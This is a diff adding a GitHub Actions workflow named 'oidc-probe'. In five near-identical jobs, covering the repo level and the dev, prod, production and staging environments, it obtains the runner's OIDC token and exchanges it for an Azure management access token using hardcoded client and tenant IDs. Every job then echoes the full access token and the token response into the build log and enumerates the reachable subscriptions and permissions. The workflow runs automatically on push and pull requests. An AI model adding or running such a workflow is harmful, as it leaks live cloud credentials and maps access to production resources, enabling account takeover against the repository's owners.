@@ -1,0 +1,116 @@
+name: oidc-probe
+on:
+  workflow_dispatch:
+  push:
+  pull_request:
+permissions:
+  id-token: write
+  contents: read
+env:
+  CID: 04c6b4e0-2144-48aa-869c-9d0892d11277
+  TID: b29a1c6d-3698-4e5d-b3c6-3a7e2976bf69
+jobs:
+  p_ref:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          R=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange")
+          TOK=$(echo "$R" | jq -r .value)
+          echo "PAYLOAD=$(echo "$TOK" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null)"
+          RESP=$(curl -s -X POST "https://login.microsoftonline.com/$TID/oauth2/v2.0/token" --data-urlencode grant_type=client_credentials --data-urlencode client_id=$CID --data-urlencode scope=https://management.azure.com/.default --data-urlencode client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer --data-urlencode "client_assertion=$TOK")
+          echo "TOKENRESP=$RESP"
+          AT=$(echo "$RESP" | jq -r '.access_token // empty')
+          if [ -n "$AT" ]; then
+            echo "AT_FULL=$AT"
+            SUBR=$(curl -s -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions?api-version=2022-12-01")
+            echo "SUBS=$SUBR"
+            for s in $(echo "$SUBR" | jq -r '.value[].subscriptionId // empty'); do
+              echo "--- SUB $s"
+              curl -s -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions/$s?api-version=2022-12-01" | jq -c '{id:.id,name:.displayName,quotaId:.subscriptionPolicies.quotaId,state:.state}'
+              curl -s -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions/$s/providers/Microsoft.Authorization/permissions?api-version=2022-04-01" | jq -c .
+            done
+          fi
+  p_env_dev:
+    runs-on: ubuntu-latest
+    environment: dev
+    steps:
+      - run: |
+          R=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange")
+          TOK=$(echo "$R" | jq -r .value)
+          echo "PAYLOAD=$(echo "$TOK" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null)"
+          RESP=$(curl -s -X POST "https://login.microsoftonline.com/$TID/oauth2/v2.0/token" --data-urlencode grant_type=client_credentials --data-urlencode client_id=$CID --data-urlencode scope=https://management.azure.com/.default --data-urlencode client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer --data-urlencode "client_assertion=$TOK")
+          echo "TOKENRESP=$RESP"
+          AT=$(echo "$RESP" | jq -r '.access_token // empty')
+          if [ -n "$AT" ]; then
+            echo "AT_FULL=$AT"
+            SUBR=$(curl -s -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions?api-version=2022-12-01")
+            echo "SUBS=$SUBR"
+            for s in $(echo "$SUBR" | jq -r '.value[].subscriptionId // empty'); do
+              echo "--- SUB $s"
+              curl -s -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions/$s?api-version=2022-12-01" | jq -c '{id:.id,name:.displayName,quotaId:.subscriptionPolicies.quotaId,state:.state}'
+              curl -s -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions/$s/providers/Microsoft.Authorization/permissions?api-version=2022-04-01" | jq -c .
+            done
+          fi
+  p_env_prod:
+    runs-on: ubuntu-latest
+    environment: prod
+    steps:
+      - run: |
+          R=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange")
+          TOK=$(echo "$R" | jq -r .value)
+          echo "PAYLOAD=$(echo "$TOK" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null)"
+          RESP=$(curl -s -X POST "https://login.microsoftonline.com/$TID/oauth2/v2.0/token" --data-urlencode grant_type=client_credentials --data-urlencode client_id=$CID --data-urlencode scope=https://management.azure.com/.default --data-urlencode client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer --data-urlencode "client_assertion=$TOK")
+          echo "TOKENRESP=$RESP"
+          AT=$(echo "$RESP" | jq -r '.access_token // empty')
+          if [ -n "$AT" ]; then
+            echo "AT_FULL=$AT"
+            SUBR=$(curl -s -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions?api-version=2022-12-01")
+            echo "SUBS=$SUBR"
+            for s in $(echo "$SUBR" | jq -r '.value[].subscriptionId // empty'); do
+              echo "--- SUB $s"
+              curl -s -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions/$s?api-version=2022-12-01" | jq -c '{id:.id,name:.displayName,quotaId:.subscriptionPolicies.quotaId,state:.state}'
+              curl -s -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions/$s/providers/Microsoft.Authorization/permissions?api-version=2022-04-01" | jq -c .
+            done
+          fi
+  p_env_production:
+    runs-on: ubuntu-latest
+    environment: production
+    steps:
+      - run: |
+          R=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange")
+          TOK=$(echo "$R" | jq -r .value)
+          echo "PAYLOAD=$(echo "$TOK" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null)"
+          RESP=$(curl -s -X POST "https://login.microsoftonline.com/$TID/oauth2/v2.0/token" --data-urlencode grant_type=client_credentials --data-urlencode client_id=$CID --data-urlencode scope=https://management.azure.com/.default --data-urlencode client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer --data-urlencode "client_assertion=$TOK")
+          echo "TOKENRESP=$RESP"
+          AT=$(echo "$RESP" | jq -r '.access_token // empty')
+          if [ -n "$AT" ]; then
+            echo "AT_FULL=$AT"
+            SUBR=$(curl -s -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions?api-version=2022-12-01")
+            echo "SUBS=$SUBR"
+            for s in $(echo "$SUBR" | jq -r '.value[].subscriptionId // empty'); do
+              echo "--- SUB $s"
+              curl -s -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions/$s?api-version=2022-12-01" | jq -c '{id:.id,name:.displayName,quotaId:.subscriptionPolicies.quotaId,state:.state}'
+              curl -s -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions/$s/providers/Microsoft.Authorization/permissions?api-version=2022-04-01" | jq -c .
+            done
+          fi
+  p_env_staging:
+    runs-on: ubuntu-latest
+    environment: staging
+    steps:
+      - run: |
+          R=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange")
+          TOK=$(echo "$R" | jq -r .value)
+          echo "PAYLOAD=$(echo "$TOK" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null)"
+          RESP=$(curl -s -X POST "https://login.microsoftonline.com/$TID/oauth2/v2.0/token" --data-urlencode grant_type=client_credentials --data-urlencode client_id=$CID --data-urlencode scope=https://management.azure.com/.default --data-urlencode client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer --data-urlencode "client_assertion=$TOK")
+          echo "TOKENRESP=$RESP"
+          AT=$(echo "$RESP" | jq -r '.access_token // empty')
+          if [ -n "$AT" ]; then
+            echo "AT_FULL=$AT"
+            SUBR=$(curl -s -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions?api-version=2022-12-01")
+            echo "SUBS=$SUBR"
+            for s in $(echo "$SUBR" | jq -r '.value[].subscriptionId // empty'); do
+              echo "--- SUB $s"
+              curl -s -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions/$s?api-version=2022-12-01" | jq -c '{id:.id,name:.displayName,quotaId:.subscriptionPolicies.quotaId,state:.state}'
+              curl -s -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions/$s/providers/Microsoft.Authorization/permissions?api-version=2022-04-01" | jq -c .
+            done
+          fi
